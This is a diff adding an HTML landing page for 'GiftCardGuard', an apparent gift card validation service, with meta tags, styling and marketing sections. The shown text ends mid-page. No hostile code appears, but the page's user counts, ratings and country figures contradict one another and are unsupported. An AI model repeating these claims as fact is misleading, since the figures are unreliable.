@@ -1,0 +1,1774 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Secure gift card validation service. Verify Amazon, Apple, Google Play, Steam and 500+ gift cards with advanced encryption. Trusted by 50K+ users in 120+ countries.">
+    <meta name="keywords" content="gift card validation, gift card verification, check gift card balance, validate gift cards, secure gift card checker, Amazon gift card validator, Apple gift card verification">
+    <meta name="author" content="GiftCardGuard">
+    <meta name="robots" content="index, follow">
+    
+    <!-- Open Graph / Facebook -->
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="https://giftcardguard.com/">
+    <meta property="og:title" content="GiftCardGuard - Secure Gift Card Validation Service">
+    <meta property="og:description" content="Verify and validate your gift cards with industry-leading security. Fast, reliable, and trusted by 50K+ users worldwide.">
+    <meta property="og:image" content="https://giftcardguard.com/og-image.jpg">
+
+    <!-- Twitter -->
+    <meta property="twitter:card" content="summary_large_image">
+    <meta property="twitter:url" content="https://giftcardguard.com/">
+    <meta property="twitter:title" content="GiftCardGuard - Secure Gift Card Validation">
+    <meta property="twitter:description" content="Verify and validate your gift cards with industry-leading security. Fast, reliable, and trusted by 50K+ users worldwide.">
+    <meta property="twitter:image" content="https://giftcardguard.com/twitter-image.jpg">
+
+    <!-- Canonical URL -->
+    <link rel="canonical" href="https://giftcardguard.com/">
+    
+    <!-- Favicon -->
+    <link rel="icon" type="image/x-icon" href="/favicon.ico">
+    
+    <title>GiftCardGuard - Secure Gift Card Validation & Verification Service | Check Gift Card Balance</title>
+
+    <!-- Schema.org structured data -->
+
+    <script type="application/ld+json">
+    {
+      "@context": "https://schema.org",
+      "@type": "Organization",
+      "name": "GiftCardGuard",
+      "url": "https://giftcardguard.com",
+      "logo": "https://giftcardguard.com/logo.png",
+      "description": "Secure gift card validation and verification service trusted by 50K+ users worldwide",
+      "address": {
+        "@type": "PostalAddress",
+        "addressLocality": "San Francisco",
+        "addressRegion": "CA",
+        "addressCountry": "USA"
+      },
+      "contactPoint": {
+        "@type": "ContactPoint",
+        "telephone": "+1-555-836-1637",
+        "contactType": "Customer Service",
+        "email": "support@giftcardguard.com"
+      },
+      "aggregateRating": {
+        "@type": "AggregateRating",
+        "ratingValue": "4.9",
+        "reviewCount": "50000",
+        "bestRating": "5",
+        "worstRating": "1"
+      },
+      "sameAs": [
+        "https://facebook.com/giftcardguard",
+        "https://twitter.com/giftcardguard",
+        "https://linkedin.com/company/giftcardguard"
+      ]
+    }
+    </script>
+
+    <script type="application/ld+json">
+    {
+      "@context": "https://schema.org",
+      "@type": "Service",
+      "serviceType": "Gift Card Validation Service",
+      "provider": {
+        "@type": "Organization",
+        "name": "GiftCardGuard"
+      },
+      "areaServed": {
+        "@type": "Place",
+        "name": "Worldwide"
+      },
+      "hasOfferCatalog": {
+        "@type": "OfferCatalog",
+        "name": "Gift Card Validation Services",
+        "itemListElement": [
+          {
+            "@type": "Offer",
+            "itemOffered": {
+              "@type": "Service",
+              "name": "Gift Card Validation"
+            }
+          },
+          {
+            "@type": "Offer",
+            "itemOffered": {
+              "@type": "Service",
+              "name": "Security Protocols"
+            }
+          },
+          {
+            "@type": "Offer",
+            "itemOffered": {
+              "@type": "Service",
+              "name": "Mobile Validation API"
+            }
+          }
+        ]
+      }
+    }
+    </script>
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary: #FF6B35;
+            --primary-dark: #E85A28;
+            --primary-light: #FF8557;
+            --dark: #1a1a2e;
+            --light-bg: #f5f7fa;
+            --white: #ffffff;
+            --text-dark: #2d3748;
+            --text-light: #718096;
+            --border: #e2e8f0;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            line-height: 1.6;
+            color: var(--text-dark);
+            overflow-x: hidden;
+        }
+
+        /* Navigation */
+        header {
+            width: 100%;
+            position: sticky;
+            top: 0;
+            z-index: 1000;
+            background: var(--white);
+            box-shadow: 0 2px 10px rgba(0,0,0,0.05);
+        }
+
+        nav {
+            background: var(--white);
+            padding: 1.2rem 5%;
+        }
+
+        .nav-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo {
+            font-size: 1.5rem;
+            font-weight: 700;
+            color: var(--dark);
+        }
+
+        .logo span {
+            color: var(--primary);
+        }
+
+        .nav-links {
+            display: flex;
+            gap: 2rem;
+            list-style: none;
+        }
+
+        .nav-links a {
+            text-decoration: none;
+            color: var(--text-dark);
+            font-weight: 500;
+            transition: color 0.3s;
+        }
+
+        .nav-links a:hover {
+            color: var(--primary);
+        }
+
+        .btn-primary {
+            background: var(--primary);
+            color: var(--white);
+            padding: 0.8rem 1.8rem;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-decoration: none;
+            display: inline-block;
+        }
+
+          .btn-primary-nav {
+            background: var(--primary);
+            color: var(--white);
+            padding: 0.8rem 1.8rem;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-decoration: none;
+            display: inline-block;
+        }
+
+        .btn-primary:hover {
+            background: var(--primary-dark);
+            transform: translateY(-2px);
+            box-shadow: 0 4px 15px rgba(255, 107, 53, 0.3);
+        }
+
+        .btn-primary-nav:hover {
+            background: var(--primary-dark);
+            transform: translateY(-2px);
+            box-shadow: 0 4px 15px rgba(255, 107, 53, 0.3);
+        }
+
+        /* Hero Section */
+        .hero {
+            background: linear-gradient(135deg, #f5f7fa 0%, #ffffff 100%);
+            padding: 5rem 5% 4rem;
+            min-height: 600px;
+        }
+
+        .hero-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 3rem;
+            align-items: center;
+        }
+
+        .hero-content h1 {
+            font-size: 3rem;
+            color: var(--dark);
+            margin-bottom: 1.5rem;
+            line-height: 1.2;
+        }
+
+        .hero-content h1 span {
+            color: var(--primary);
+        }
+
+        .hero-content p {
+            font-size: 1.2rem;
+            color: var(--text-light);
+            margin-bottom: 2rem;
+            line-height: 1.8;
+        }
+
+        .hero-stats {
+            display: flex;
+            gap: 2rem;
+            margin-top: 3rem;
+        }
+
+        .stat-item {
+            text-align: center;
+        }
+
+        .stat-number {
+            font-size: 2rem;
+            font-weight: 700;
+            color: var(--primary);
+            display: block;
+        }
+
+        .stat-label {
+            font-size: 0.9rem;
+            color: var(--text-light);
+        }
+
+        .hero-visual {
+            position: relative;
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 1rem;
+            padding: 2rem;
+        }
+
+        .gift-card {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            border-radius: 12px;
+            padding: 1.5rem 1rem;
+            color: white;
+            text-align: center;
+            font-weight: 600;
+            font-size: 0.85rem;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            transition: transform 0.3s;
+            aspect-ratio: 1.6/1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .gift-card:hover {
+            transform: translateY(-5px);
+        }
+
+        .gift-card:nth-child(even) {
+            background: linear-gradient(135deg, var(--dark), #2d3748);
+        }
+
+        /* Stats Banner */
+        .stats-banner {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            padding: 3rem 5%;
+            margin: 4rem 0;
+        }
+
+        .stats-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 3rem;
+            text-align: center;
+        }
+
+        .stat-box h3 {
+            font-size: 3rem;
+            color: var(--white);
+            margin-bottom: 0.5rem;
+        }
+
+        .stat-box p {
+            color: rgba(255,255,255,0.9);
+            font-size: 1.1rem;
+        }
+
+        /* Trending Section */
+        .trending {
+            padding: 5rem 5%;
+            background: var(--white);
+        }
+
+        .section-header {
+            text-align: center;
+            margin-bottom: 3rem;
+        }
+
+        .section-header h2 {
+            font-size: 2.5rem;
+            color: var(--dark);
+            margin-bottom: 1rem;
+        }
+
+        .section-header h2 span {
+            color: var(--primary);
+        }
+
+        .section-header p {
+            font-size: 1.1rem;
+            color: var(--text-light);
+        }
+
+        .cards-grid {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 2rem;
+        }
+
+        .card-item {
+            background: var(--white);
+            border: 2px solid var(--border);
+            border-radius: 16px;
+            padding: 2rem;
+            transition: all 0.3s;
+        }
+
+        .card-item:hover {
+            border-color: var(--primary);
+            box-shadow: 0 10px 30px rgba(255, 107, 53, 0.15);
+            transform: translateY(-5px);
+        }
+
+        .card-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 1.5rem;
+        }
+
+        .card-name {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .card-icon {
+            width: 50px;
+            height: 50px;
+            background: var(--border);
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.5rem;
+        }
+
+        .card-name h3 {
+            font-size: 1.3rem;
+            color: var(--dark);
+        }
+
+        .card-rank {
+            background: var(--primary);
+            color: var(--white);
+            padding: 0.3rem 0.8rem;
+            border-radius: 20px;
+            font-size: 0.85rem;
+            font-weight: 600;
+        }
+
+        .card-info {
+            display: flex;
+            flex-direction: column;
+            gap: 0.8rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .info-row {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            color: var(--text-light);
+            font-size: 0.95rem;
+        }
+
+        .rating {
+            color: #fbbf24;
+            font-weight: 600;
+        }
+
+        .btn-secondary {
+            width: 100%;
+            background: var(--primary);
+            color: var(--white);
+            padding: 1rem;
+            border: none;
+            border-radius: 8px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .btn-secondary:hover {
+            background: var(--primary-dark);
+        }
+
+        /* Solutions Section */
+        .solutions {
+            padding: 5rem 5%;
+            background: var(--light-bg);
+        }
+
+        .solutions-grid {
+            max-width: 1200px;
+            margin: 3rem auto 0;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 3rem;
+            align-items: center;
+        }
+
+        .solutions-content {
+            background: rgba(255, 107, 53, 0.05);
+            padding: 3rem;
+            border-radius: 20px;
+            border: 2px solid rgba(255, 107, 53, 0.1);
+        }
+
+        .solutions-content p {
+            font-size: 1.1rem;
+            line-height: 1.8;
+            color: var(--text-dark);
+            margin-bottom: 2rem;
+        }
+
+        .solutions-visual {
+            position: relative;
+        }
+
+        .validation-circle {
+            width: 350px;
+            height: 350px;
+            margin: 0 auto;
+            border-radius: 50%;
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            color: var(--white);
+            box-shadow: 0 20px 60px rgba(255, 107, 53, 0.3);
+            position: relative;
+        }
+
+        .validation-circle::before {
+            content: '';
+            position: absolute;
+            width: 120%;
+            height: 120%;
+            border: 3px solid rgba(255, 107, 53, 0.2);
+            border-radius: 50%;
+            animation: pulse 3s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.1); opacity: 0.5; }
+        }
+
+        .validation-circle h3 {
+            font-size: 1.2rem;
+            margin-bottom: 1rem;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+        }
+
+        .validation-circle h2 {
+            font-size: 2rem;
+            font-weight: 700;
+        }
+
+        .feature-badges {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 1rem;
+            margin-top: 2rem;
+        }
+
+        .badge {
+            background: var(--white);
+            padding: 1rem;
+            border-radius: 12px;
+            text-align: center;
+            font-weight: 600;
+            color: var(--primary);
+            border: 2px solid var(--primary);
+        }
+
+        /* Services Section */
+        .services {
+            padding: 5rem 5%;
+            background: var(--white);
+        }
+
+        .services-grid {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 2rem;
+        }
+
+        .service-card {
+            background: var(--white);
+            border: 2px solid var(--border);
+            border-radius: 16px;
+            padding: 2.5rem;
+            transition: all 0.3s;
+        }
+
+        .service-card:hover {
+            border-color: var(--primary);
+            box-shadow: 0 10px 30px rgba(255, 107, 53, 0.1);
+        }
+
+        .service-icon {
+            width: 60px;
+            height: 60px;
+            background: linear-gradient(135deg, rgba(255, 107, 53, 0.1), rgba(255, 107, 53, 0.2));
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 2rem;
+            margin-bottom: 1.5rem;
+            color: var(--primary);
+        }
+
+        .service-card h3 {
+            font-size: 1.5rem;
+            color: var(--dark);
+            margin-bottom: 1rem;
+        }
+
+        .service-card p {
+            color: var(--text-light);
+            line-height: 1.8;
+        }
+
+        /* Features Section */
+        .features {
+            padding: 5rem 5%;
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+        }
+
+        .features .section-header h2,
+        .features .section-header p {
+            color: var(--white);
+        }
+
+        .features-grid {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 2rem;
+        }
+
+        .feature-box {
+            background: rgba(255, 255, 255, 0.1);
+            border: 2px solid rgba(255, 255, 255, 0.2);
+            border-radius: 12px;
+            padding: 2rem 1.5rem;
+            text-align: center;
+            transition: all 0.3s;
+            backdrop-filter: blur(10px);
+        }
+
+        .feature-box:hover {
+            background: rgba(255, 255, 255, 0.15);
+            transform: translateY(-5px);
+        }
+
+        .feature-box::before {
+            content: '✓';
+            display: block;
+            width: 40px;
+            height: 40px;
+            background: var(--white);
+            color: var(--primary);
+            border-radius: 50%;
+            margin: 0 auto 1rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            font-size: 1.5rem;
+        }
+
+        .feature-box p {
+            color: var(--white);
+            font-weight: 500;
+        }
+
+        /* Testimonials Section */
+        .testimonials {
+            padding: 5rem 5%;
+            background: var(--light-bg);
+        }
+
+        .testimonials-grid {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 2rem;
+        }
+
+        .stats-row {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 2rem;
+            margin-bottom: 3rem;
+        }
+
+        .stat-card {
+            background: var(--white);
+            padding: 2rem;
+            border-radius: 12px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.05);
+        }
+
+        .stat-icon {
+            font-size: 2.5rem;
+            color: var(--primary);
+            margin-bottom: 1rem;
+        }
+
+        .stat-card h3 {
+            font-size: 2rem;
+            color: var(--dark);
+            margin-bottom: 0.5rem;
+        }
+
+        .stat-card p {
+            color: var(--text-light);
+        }
+
+        .testimonial-card {
+            background: var(--white);
+            padding: 2rem;
+            border-radius: 16px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.05);
+        }
+
+        .testimonial-header {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .avatar {
+            width: 50px;
+            height: 50px;
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.5rem;
+        }
+
+        .testimonial-info h4 {
+            color: var(--dark);
+            margin-bottom: 0.2rem;
+        }
+
+        .testimonial-info p {
+            color: var(--text-light);
+            font-size: 0.9rem;
+        }
+
+        .stars {
+            color: #fbbf24;
+            font-size: 1.2rem;
+            margin-bottom: 1rem;
+        }
+
+        .testimonial-card blockquote {
+            color: var(--text-dark);
+            font-style: italic;
+            line-height: 1.8;
+        }
+
+        /* FAQ Section */
+        .faq {
+            padding: 5rem 5%;
+            background: var(--white);
+        }
+
+        .faq-container {
+            max-width: 800px;
+            margin: 0 auto;
+        }
+
+        .faq-item {
+            background: var(--white);
+            border: 2px solid var(--border);
+            border-radius: 12px;
+            margin-bottom: 1rem;
+            overflow: hidden;
+            transition: all 0.3s;
+        }
+
+        .faq-item:hover {
+            border-color: var(--primary);
+        }
+
+        .faq-question {
+            padding: 1.5rem;
+            font-weight: 600;
+            color: var(--dark);
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .faq-answer {
+            padding: 0 1.5rem 1.5rem;
+            color: var(--text-light);
+            line-height: 1.8;
+            display: none;
+        }
+
+        /* Footer */
+        footer {
+            background: var(--dark);
+            padding: 3rem 5% 2rem;
+            color: rgba(255,255,255,0.8);
+        }
+
+        .footer-container {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: grid;
+            grid-template-columns: 2fr 1fr 1fr 1fr;
+            gap: 3rem;
+            margin-bottom: 2rem;
+        }
+
+        .footer-about h3 {
+            color: var(--white);
+            margin-bottom: 1rem;
+        }
+
+        .footer-about h3 span {
+            color: var(--primary);
+        }
+
+        .footer-about p {
+            line-height: 1.8;
+            margin-bottom: 1rem;
+        }
+
+        .social-links {
+            display: flex;
+            gap: 1rem;
+        }
+
+        .social-links a {
+            width: 35px;
+            height: 35px;
+            background: rgba(255,255,255,0.1);
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--white);
+            transition: all 0.3s;
+            text-decoration: none;
+        }
+
+        .social-links a:hover {
+            background: var(--primary);
+        }
+
+        .footer-section h4 {
+            color: var(--white);
+            margin-bottom: 1rem;
+        }
+
+        .footer-section ul {
+            list-style: none;
+        }
+
+        .footer-section ul li {
+            margin-bottom: 0.8rem;
+        }
+
+        .footer-section a {
+            color: rgba(255,255,255,0.8);
+            text-decoration: none;
+            transition: color 0.3s;
+        }
+
+        .footer-section a:hover {
+            color: var(--primary);
+        }
+
+        .footer-bottom {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding-top: 2rem;
+            border-top: 1px solid rgba(255,255,255,0.1);
+            text-align: center;
+        }
+
+        /* Modal Styles */
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 2000;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            backdrop-filter: blur(5px);
+            animation: fadeIn 0.3s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .modal.active {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 1rem;
+        }
+
+        .modal-content {
+            background: var(--white);
+            border-radius: 20px;
+            padding: 2.5rem;
+            width: 100%;
+            max-width: 500px;
+            position: relative;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            animation: slideUp 0.3s ease;
+        }
+
+        @keyframes slideUp {
+            from {
+                transform: translateY(50px);
+                opacity: 0;
+            }
+            to {
+                transform: translateY(0);
+                opacity: 1;
+            }
+        }
+
+        .modal-header {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+            margin-bottom: 2rem;
+            padding-bottom: 1rem;
+            border-bottom: 2px solid var(--border);
+        }
+
+        .modal-icon {
+            width: 50px;
+            height: 50px;
+            /* background: var(--border); */
+            border-radius: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.5rem;
+        }
+
+        .modal-header h2 {
+            color: var(--dark);
+            font-size: 1.5rem;
+            margin: 0;
+        }
+
+        .close-modal {
+            position: absolute;
+            top: 1.5rem;
+            right: 1.5rem;
+            background: var(--light-bg);
+            border: none;
+            width: 35px;
+            height: 35px;
+            border-radius: 50%;
+            font-size: 1.5rem;
+            cursor: pointer;
+            color: var(--text-dark);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s;
+        }
+
+        .close-modal:hover {
+            background: var(--primary);
+            color: var(--white);
+            transform: rotate(90deg);
+        }
+
+        .form-group {
+            margin-bottom: 1.5rem;
+        }
+
+        .form-group label {
+            display: block;
+            color: var(--dark);
+            font-weight: 600;
+            margin-bottom: 0.5rem;
+            font-size: 0.95rem;
+        }
+
+        .form-group label span {
+            color: var(--primary);
+        }
+
+        .form-group input,
+        .form-group select {
+            width: 100%;
+            padding: 0.9rem 1rem;
+            border: 2px solid var(--border);
+            border-radius: 10px;
+            font-size: 1rem;
+            color: var(--text-dark);
+            transition: all 0.3s;
+            font-family: inherit;
+            background: var(--white);
+        }
+
+        .form-group input:focus,
+        .form-group select:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(255, 107, 53, 0.1);
+        }
+
+        .form-group input::placeholder {
+            color: var(--text-light);
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 1rem;
+            background: var(--primary);
+            color: var(--white);
+            border: none;
+            border-radius: 10px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 1rem;
+        }
+
+        .submit-btn:hover {
+            background: var(--primary-dark);
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(255, 107, 53, 0.3);
+        }
+
+        .submit-btn:active {
+            transform: translateY(0);
+        }
+
+        /* Mobile Responsive */
+        @media (max-width: 768px) {
+            .nav-links {
+                display: none;
+            }
+
+            .hero-container,
+            .solutions-grid,
+            .cards-grid,
+            .services-grid,
+            .testimonials-grid,
+            .footer-container {
+                grid-template-columns: 1fr;
+            }
+
+            .features-grid {
+                grid-template-columns: repeat(2, 1fr);
+            }
+
+            .stats-container,
+            .stats-row {
+                grid-template-columns: 1fr;
+            }
+
+            .hero-content h1 {
+                font-size: 2rem;
+            }
+
+            .hero-visual {
+                grid-template-columns: repeat(2, 1fr);
+            }
+
+            .validation-circle {
+                width: 250px;
+                height: 250px;
+            }
+
+            .modal-content {
+                padding: 2rem 1.5rem;
+                margin: 1rem;
+            }
+
+            .modal-header h2 {
+                font-size: 1.2rem;
+            }
+
+                .section-header h2 {
+                font-size: 32px;
+                line-height: 38px;
+            }
+
+               .btn-primary-nav {
+            padding: 0.4rem 1.2rem;
+            border: none;
+            border-radius: 6px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            text-decoration: none;
+            display: inline-block;
+        }
+        }
+    </style>
+</head>
+<body>
+    <!-- Navigation -->
+    <header>
+        <nav role="navigation" aria-label="Main navigation">
+            <div class="nav-container">
+                <div class="logo">Gift<span>CardGuard</span></div>
+                <ul class="nav-links">
+                    <li><a href="#home">Home</a></li>
+                    <li><a href="#about">About</a></li>
+                    <li><a href="#services">Services</a></li>
+                    <li><a href="#contact">Contact</a></li>
+                </ul>
+                <a href="#validate" class="btn-primary-nav" aria-label="Validate gift card now">Validate Now →</a>
+            </div>
+        </nav>
+    </header>
+
+    <!-- Hero Section -->
+    <section class="hero" id="home">
+        <div class="hero-container">
+            <div class="hero-content">
+                <h1>Secure Gift Card <span>Verification</span></h1>
+                <p>Confirm Your Gift's Authenticity with Ease. Experience Hassle-Free Verification and Ensure Your Gift Card Delivers the Perfect Surprise. Trust, Verify, and Make Every Gift Unforgettable!</p>
+                <button class="btn-primary" aria-label="Start gift card verification">🎁 Verify Now</button>
+                <div class="hero-stats">
+                    <div class="stat-item">
+                        <span class="stat-number">10K+</span>
+                        <span class="stat-label">Verified Gift Cards</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-number">50+</span>
+                        <span class="stat-label">Security Protocols</span>
+                    </div>
+                    <div class="stat-item">
+                        <span class="stat-number">150+</span>
+                        <span class="stat-label">Countries Supported</span>
+                    </div>
+                </div>
+            </div>
+            <div class="hero-visual">
+                <div class="gift-card">Amazon</div>
+                <div class="gift-card">Apple</div>
+                <div class="gift-card">Steam</div>
+                <div class="gift-card">Netflix</div>
+                <div class="gift-card">Spotify</div>
+                <div class="gift-card">Uber</div>
+                <div class="gift-card">Google</div>
+                <div class="gift-card">Walmart</div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Stats Banner -->
+    <div class="stats-banner">
+        <div class="stats-container">
+            <div class="stat-box">
+                <h3>500+</h3>
+                <p>Gift Cards Validated</p>
+            </div>
+            <div class="stat-box">
+                <h3>50+</h3>
+                <p>Security Protocols</p>
+            </div>
+            <div class="stat-box">
+                <h3>150+</h3>
+                <p>Countries Supported</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Trending Section -->
+    <section class="trending" id="trending">
+        <div class="section-header">
+            <h2>📈 This Week's <span>Trending Gift Cards</span></h2>
+            <p>Discover the most popular gift cards verified by thousands of users worldwide</p>
+        </div>
+        <div class="cards-grid">
+            <div class="card-item">
+                <div class="card-header">
+                    <div class="card-name">
+                        <div class="card-icon">🛒</div>
+                        <h3>Amazon</h3>
+                    </div>
+                    <span class="card-rank">#1</span>
+                </div>
+                <div class="card-info">
+                    <div class="info-row">
+                        <span class="rating">⭐ 4.9 rating</span>
+                    </div>
+                    <div class="info-row">
+                        🔵 15.2K verified users
+                    </div>
+                </div>
+                <button class="btn-secondary">Verify Amazon Card</button>
+            </div>
+
+            <div class="card-item">
+                <div class="card-header">
+                    <div class="card-name">
+                        <div class="card-icon">🍎</div>
+                        <h3>Apple</h3>
+                    </div>
+                    <span class="card-rank">#2</span>
+                </div>
+                <div class="card-info">
+                    <div class="info-row">
+                        <span class="rating">⭐ 4.8 rating</span>
+                    </div>
+                    <div class="info-row">
+                        🔵 12.8K verified users
+                    </div>
+                </div>
+                <button class="btn-secondary">Verify Apple Card</button>
+            </div>
+
+            <div class="card-item">
+                <div class="card-header">
+                    <div class="card-name">
+                        <div class="card-icon">📱</div>
+                        <h3>Google Play</h3>
+                    </div>
+                    <span class="card-rank">#3</span>
+                </div>
+                <div class="card-info">
+                    <div class="info-row">
+                        <span class="rating">⭐ 4.7 rating</span>
+                    </div>
+                    <div class="info-row">
+                        🔵 10.5K verified users
+                    </div>
+                </div>
+                <button class="btn-secondary">Verify Google Play Card</button>
+            </div>
+
+            <div class="card-item">
+                <div class="card-header">
+                    <div class="card-name">
+                        <div class="card-icon">🎮</div>
+                        <h3>Steam</h3>
+                    </div>
+                    <span class="card-rank">#4</span>
+                </div>
+                <div class="card-info">
+                    <div class="info-row">
+                        <span class="rating">⭐ 4.9 rating</span>
+                    </div>
+                    <div class="info-row">
+                        🔵 8.9K verified users
+                    </div>
+                </div>
+                <button class="btn-secondary">Verify Steam Card</button>
+            </div>
+
+            <div class="card-item">
+                <div class="card-header">
+                    <div class="card-name">
+                        <div class="card-icon">🛍️</div>
+                        <h3>Walmart</h3>
+                    </div>
+                    <span class="card-rank">#5</span>
+                </div>
+                <div class="card-info">
+                    <div class="info-row">
+                        <span class="rating">⭐ 4.6 rating</span>
+                    </div>
+                    <div class="info-row">
+                        🔵 7.3K verified users
+                    </div>
+                </div>
+                <button class="btn-secondary">Verify Walmart Card</button>
+            </div>
+
+            <div class="card-item">
+                <div class="card-header">
+                    <div class="card-name">
+                        <div class="card-icon">🎯</div>
+                        <h3>Target</h3>
+                    </div>
+                    <span class="card-rank">#6</span>
+                </div>
+                <div class="card-info">
+                    <div class="info-row">
+                        <span class="rating">⭐ 4.5 rating</span>
+                    </div>
+                    <div class="info-row">
+                        🔵 6.1K verified users
+                    </div>
+                </div>
+                <button class="btn-secondary">Verify Target Card</button>
+            </div>
+        </div>
+    </section>
+
+    <!-- Solutions Section -->
+    <section class="solutions" id="about">
+        <div class="section-header">
+            <h2>Specialized Gift Card Solutions<br>For <span>Safe Validation</span></h2>
+            <p>At GiftCardGuard, security is our top priority. Whether you're launching a new gift card program or scaling your existing solution, we offer a robust infrastructure that ensures the safe management of validation transactions, automates card verification.</p>
+        </div>
+        <div class="solutions-grid">
+            <div class="solutions-content">
+                <p>Specializing in custom validation systems for the gift card space, our expert team works closely with you to create a secure, seamless, and professional validation experience. We aim to inspire trust and drive conversions at every step.</p>
+                <p>From deploying smart validation algorithms to designing tailored verification flows, GiftCardGuard empowers you to launch, fund, and grow your gift card program with total confidence and maximum security.</p>
+                <div class="feature-badges">
+                    <div class="badge">🔒 Secure</div>
+                    <div class="badge">⚡ Fast</div>
+                </div>
+            </div>
+            <div class="solutions-visual">
+                <div class="validation-circle">
+                    <h3>Gift Card</h3>
+                    <h2>VALIDATION</h2>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Services Section -->
+    <section class="services" id="services">
+        <div class="section-header">
+            <h2>Our <span>Services</span></h2>
+            <p>Comprehensive gift card validation solutions designed for modern businesses</p>
+        </div>
+        <div class="services-grid">
+            <div class="service-card">
+                <div class="service-icon">💳</div>
+                <h3>Gift Card Validation</h3>
+                <p>Every rule is locked into the code—fully automated, manipulation-proof, and transparent from start to finish.</p>
+            </div>
+            <div class="service-card">
+                <div class="service-icon">🛡️</div>
+                <h3>Custom Security Protocols</h3>
+                <p>Tailored to your requirements, our security solutions strengthen card protection and incentivize safe usage.</p>
+            </div>
+            <div class="service-card">
+                <div class="service-icon">📱</div>
+                <h3>Mobile Validation API</h3>
+                <p>Easily integrate our validation system into your app, or go deeper with a flexible API for full custom control.</p>
+            </div>
+            <div class="service-card">
+                <div class="service-icon">⚙️</div>
+                <h3>Easy Integration</h3>
+                <p>With our lightweight SDK, you can integrate seamlessly—no matter what tools or stack you're using.</p>
+            </div>
+            <div class="service-card">
+                <div class="service-icon">🚀</div>
+                <h3>One-Click Smart Contract Deployment</h3>
+                <p>Deploy secure validation contracts with a single click, ensuring maximum protection for your gift card operations.</p>
+            </div>
+            <div class="service-card">
+                <div class="service-icon">📊</div>
+                <h3>Real-Time Revenue Analytics</h3>
